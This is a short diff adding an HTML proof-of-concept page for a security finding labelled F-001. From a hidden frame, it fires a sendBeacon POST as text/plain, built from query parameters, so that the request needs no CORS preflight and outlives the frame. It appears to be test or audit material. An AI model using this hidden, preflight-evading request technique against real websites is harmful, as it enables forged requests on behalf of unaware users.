@@ -1,0 +1,16 @@
+<!doctype html>
+<meta charset="utf-8">
+<script>
+// F-001 static PoC: the hidden frame that sends the request.
+// sendBeacon always sends a POST that the browser keeps alive even if this frame goes away.
+// The body is sent as text/plain, which needs no CORS preflight.
+(function () {
+  const p = new URLSearchParams(location.search);
+  const to = p.get('to') || '';
+  const delay = parseInt(p.get('d') || '1500', 10) || 1500;
+  const body = p.get('body') || '';
+  navigator.sendBeacon('stall?d=' + delay + '&to=' + encodeURIComponent(to),
+                       new Blob([body], { type: 'text/plain' }));
+  parent.postMessage('f001:fired', location.origin);
+})();
+</script>
